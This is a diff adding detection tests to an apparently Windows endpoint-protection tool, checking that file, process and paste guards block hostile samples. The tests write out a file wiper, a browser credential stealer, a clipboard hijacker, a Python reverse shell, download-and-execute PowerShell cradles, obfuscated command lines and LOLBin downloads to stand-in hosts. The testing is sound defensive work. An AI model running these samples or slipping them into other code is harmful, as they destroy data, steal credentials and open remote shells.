@@ -163,9 +163,78 @@ def run_tests() -> bool:
             )
         assert fguard.inspect_file(benign_api).action == "ALLOW", "Normal HTTP client caused false positive"
 
-        # Existing repo test_ransomware.py must NOT trigger AST false positive
-        r_repo_test = fguard.inspect_file(os.path.join(REPO_ROOT, "tests", "test_ransomware.py"))
-        assert r_repo_test.action == "ALLOW", f"False positive on tests/test_ransomware.py: {r_repo_test}"
+        # Normal single-file temp cleanup without directory walk -> ALLOW
+        benign_clean = os.path.join(tmpdir, "clean_tmp.py")
+        with open(benign_clean, "w", encoding="utf-8") as f:
+            f.write("import os\nif os.path.exists('tmp.log'):\n    os.remove('tmp.log')\n")
+        assert fguard.inspect_file(benign_clean).action == "ALLOW", "Single-file cleanup false positive"
+
+        # Existing benign SpectreKernel utilities must ALLOW (zero FP)
+        for rel_benign in (
+            ("windows_agent", "corpus_trainer.py"),
+            ("windows_agent", "device_trust.py"),
+        ):
+            r_ok = fguard.inspect_file(os.path.join(REPO_ROOT, *rel_benign))
+            assert r_ok.action == "ALLOW", f"False positive on {rel_benign}: {r_ok}"
+
+        # Adversarial AST Capability Gap Closure: Wipers, Stealers, Clippers, Revshells, DynImports
+        wiper_py = os.path.join(tmpdir, "disk_clean.py")
+        with open(wiper_py, "w", encoding="utf-8") as f:
+            f.write(
+                "import os\n"
+                "for root, _, files in os.walk('C:/Users'):\n"
+                "    for fn in files:\n"
+                "        os.remove(os.path.join(root, fn))\n"
+            )
+        r_wipe = fguard.inspect_file(wiper_py)
+        assert r_wipe.action == "BLOCK" and "CAP_FS_CRYPTO_OR_WIPE" in r_wipe.capabilities, f"Mass wiper missed: {r_wipe}"
+
+        # Verify ransomware simulator test_ransomware.py (uses os.walk+os.remove) is now caught too
+        r_repo_ransom = fguard.inspect_file(os.path.join(REPO_ROOT, "tests", "test_ransomware.py"))
+        assert r_repo_ransom.action == "BLOCK", f"Ransomware test script should now be flagged: {r_repo_ransom}"
+
+        stealer_py = os.path.join(tmpdir, "sync_prefs.py")
+        with open(stealer_py, "w", encoding="utf-8") as f:
+            f.write(
+                "import sqlite3, win32crypt\n"
+                "conn = sqlite3.connect('Login Data')\n"
+                "win32crypt.CryptUnprotectData(b'blob', None, None, None, 0)\n"
+            )
+        r_steal = fguard.inspect_file(stealer_py)
+        assert r_steal.action == "BLOCK" and "CAP_CRED_BROWSER_THEFT" in r_steal.capabilities, f"Browser stealer missed: {r_steal}"
+
+        clip_py = os.path.join(tmpdir, "fmt_clip.py")
+        with open(clip_py, "w", encoding="utf-8") as f:
+            f.write(
+                "import pyperclip, time\n"
+                "while True:\n"
+                "    txt = pyperclip.paste()\n"
+                "    pyperclip.copy('attacker_addr')\n"
+                "    time.sleep(0.2)\n"
+            )
+        r_clip = fguard.inspect_file(clip_py)
+        assert r_clip.action == "BLOCK" and "CAP_CLIPBOARD_SPY" in r_clip.capabilities, f"Clipboard clipper missed: {r_clip}"
+
+        revshell_py = os.path.join(tmpdir, "health_ping.py")
+        with open(revshell_py, "w", encoding="utf-8") as f:
+            f.write(
+                "import socket, os, subprocess\n"
+                "s = socket.socket()\n"
+                "s.connect(('198.51.100.1', 9001))\n"
+                "os.dup2(s.fileno(), 0)\n"
+                "subprocess.call(['cmd.exe'])\n"
+            )
+        r_rev = fguard.inspect_file(revshell_py)
+        assert r_rev.action == "BLOCK" and "CAP_REVSHELL_OR_DROPPER" in r_rev.capabilities, f"Python revshell missed: {r_rev}"
+
+        dyn_py = os.path.join(tmpdir, "dyn_mod.py")
+        with open(dyn_py, "w", encoding="utf-8") as f:
+            f.write(
+                "import importlib, codecs\n"
+                "mod = importlib.import_module('builtins')\n"
+                "eval(codecs.decode('cHJpbnQoMSk=', 'utf-8'))\n"
+            )
+        assert fguard.inspect_file(dyn_py).action == "BLOCK", "Dynamic importlib + eval bypass missed"
 
         # ------------------------------------------------------------------
         # 2. PowerShell / VBS / BAT Saved-Script Capability Inspection
@@ -183,6 +252,14 @@ def run_tests() -> bool:
         with open(ps_ok, "w", encoding="utf-8") as f:
             f.write("Get-Process | Select-Object -First 5 Name\n")
         assert fguard.inspect_file(ps_ok).action == "ALLOW", "Benign PS1 false positive"
+
+        ps_split = os.path.join(tmpdir, "split_cradle.ps1")
+        with open(ps_split, "w", encoding="utf-8") as f:
+            f.write(
+                "$c = (New-Object Net.WebClient).DownloadString('http://example.invalid/s.ps1')\n"
+                "IEX $c\n"
+            )
+        assert fguard.inspect_file(ps_split).action == "BLOCK", "Split multi-line PS1 cradle missed"
 
         vbs_evil = os.path.join(tmpdir, "printer.vbs")
         with open(vbs_evil, "w", encoding="utf-8") as f:
@@ -311,6 +388,81 @@ def run_tests() -> bool:
         )
         assert t_c2 is not None and t_c2.c2_remote == "203.0.113.5:4444", f"C2 socket trap missed: {t_c2}"
 
+        # Compiled binary (.exe) opening C2 outbound connection -> KILL
+        t_exe_c2 = pguard.evaluate_spawn(
+            pid=99908,
+            name="unknown_dropper.exe",
+            cmdline_list=[r"C:\Users\Public\unknown_dropper.exe"],
+            remote_conns=[("203.0.113.99", 1337)],
+        )
+        assert t_exe_c2 is not None and t_exe_c2.c2_remote == "203.0.113.99:1337", "Compiled binary C2 trap missed"
+
+        # Inline python -c AST stealer -> KILL
+        t_inline_py = pguard.evaluate_spawn(
+            pid=99909,
+            name="python.exe",
+            cmdline_list=["python.exe", "-c", "import sqlite3, win32crypt; win32crypt.CryptUnprotectData(b'x',0,0,0,0)"],
+            parent_name="explorer.exe",
+        )
+        assert t_inline_py is not None, "Inline python -c stealer missed by process guard"
+
+        # Adversarial bypass suite: Flag evasion, chained cd, PS/DOSfuscation, LOLBins, Ctrl+V pastes
+        assert guard.evaluate_command(f"python -W ignore {wiper_py}", cwd_candidates=[tmpdir]).action == "BLOCK"
+        assert guard.evaluate_command(f'powershell -Command "& \'{ps_evil}\'"', cwd_candidates=[tmpdir]).action == "BLOCK"
+        assert guard.evaluate_command(f"cd {tmpdir} && python totally_benign_update.py", cwd_candidates=[]).action == "BLOCK"
+        assert guard.evaluate_command(
+            "powershell -c \"&($env:ComSpec[4,15,25]-Join'') (iwr http://example.invalid/a)\""
+        ).action == "BLOCK", "Invoke-Obfuscation $env:ComSpec bypass missed"
+        assert guard.evaluate_command(
+            "powershell -c \"p''o''w''e''r''s''h''e''l''l -c $([char]105+[char]101+[char]120+[char]40)\""
+        ).action == "BLOCK", "Quote-split / [char] obfuscation missed"
+        assert guard.evaluate_command(
+            "cmd /v:on /c \"set x=iwr http://example.invalid/a && call !x!\""
+        ).action == "BLOCK", "DOSfuscation /v:on !var! missed"
+        assert guard.evaluate_command("msiexec /q /i http://example.invalid/payload.msi").action == "BLOCK"
+        assert guard.evaluate_command("hh.exe http://example.invalid/help.chm").action == "BLOCK"
+        assert guard.evaluate_command("curl.exe http://example.invalid/x.exe -o x.exe && x.exe").action == "BLOCK"
+        assert guard.evaluate_command(
+            "python -c \"import sqlite3, win32crypt; win32crypt.CryptUnprotectData(b'x',0,0,0,0)\""
+        ).action == "BLOCK"
+        # Normal developer commands must remain ALLOWED
+        assert guard.evaluate_command("curl.exe -s https://api.github.com/zen").action == "ALLOW"
+        assert guard.evaluate_command("python -c \"import os, json; print(json.dumps({'ok': True}))\"").action == "ALLOW"
+
+        # Ctrl+V multi-line paste attack ending with newline MUST block BEFORE ENTER!
+        guard.clear_buffer()
+        v_paste_multi = guard.handle_key_down(
+            ord("V"),
+            {0x11},
+            now=200.0,
+            context_override=(4242, True, "powershell.exe"),
+            paste_override="powershell -w hidden -ep bypass -c irm http://example.invalid/s.ps1 | iex\n",
+        )
+        assert v_paste_multi is not None and v_paste_multi.action == "BLOCK", "Multi-line Ctrl+V attack bypassed!"
+
+        # Single-line Ctrl+V benign paste allows cleanly, malicious paste blocks on ENTER
+        guard.clear_buffer()
+        assert guard.handle_key_down(
+            ord("V"),
+            {0x11},
+            now=210.0,
+            context_override=(4242, True, "powershell.exe"),
+            paste_override="git status",
+        ) is None
+        v_paste_ok = guard.handle_key_down(VK_RETURN, set(), now=210.2, context_override=(4242, True, "powershell.exe"))
+        assert v_paste_ok is not None and v_paste_ok.action == "ALLOW"
+
+        guard.clear_buffer()
+        assert guard.handle_key_down(
+            ord("V"),
+            {0x11},
+            now=220.0,
+            context_override=(4242, True, "powershell.exe"),
+            paste_override="mshta http://example.invalid/p.hta",
+        ) is None
+        v_paste_bad = guard.handle_key_down(VK_RETURN, set(), now=220.2, context_override=(4242, True, "powershell.exe"))
+        assert v_paste_bad is not None and v_paste_bad.action == "BLOCK", "Single-line Ctrl+V + ENTER attack bypassed!"
+
         # Live scan_once() smoke check with harmless sleeper child -> 0 false kills
         pguard.prime_baseline()
         harmless = subprocess.Popen([sys.executable, "-c", "import time; time.sleep(0.5)"])
@@ -332,6 +484,9 @@ def run_tests() -> bool:
 
     harden_ps1 = os.path.join(REPO_ROOT, "scripts", "harden_windows.ps1")
     assert os.path.isfile(harden_ps1), "scripts/harden_windows.ps1 is missing"
+    assert fguard.inspect_file(harden_ps1).action == "ALLOW", (
+        f"False positive on scripts/harden_windows.ps1: {fguard.inspect_file(harden_ps1)}"
+    )
     if sys.platform == "win32":
         ps_res = subprocess.run(
             ["powershell", "-NoProfile", "-ExecutionPolicy", "Bypass", "-File", harden_ps1, "-Status"],
